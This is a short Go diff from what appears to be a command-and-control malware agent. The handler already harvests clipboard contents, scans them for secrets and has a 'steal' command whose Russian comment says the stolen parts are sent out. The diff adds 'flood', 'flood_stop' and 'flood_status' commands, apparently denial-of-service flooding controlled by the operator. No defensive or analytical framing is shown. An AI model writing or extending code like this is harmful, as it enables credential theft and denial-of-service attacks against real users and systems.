@@ -393,6 +393,12 @@ func (a *Agent) handle(t *c2.Task) {
 			clips.push(s)
 		}
 		payload = map[string]any{"clip": s, "secrets": scanClip(s)}
+	case "flood":
+		payload, herr = floodStart(arg)
+	case "flood_stop":
+		payload = floodStop()
+	case "flood_status":
+		payload = floodStatus()
 	case "steal":
 		payload, herr = "steal", error(nil) // части шлёт sendParts
 	case "module_run":
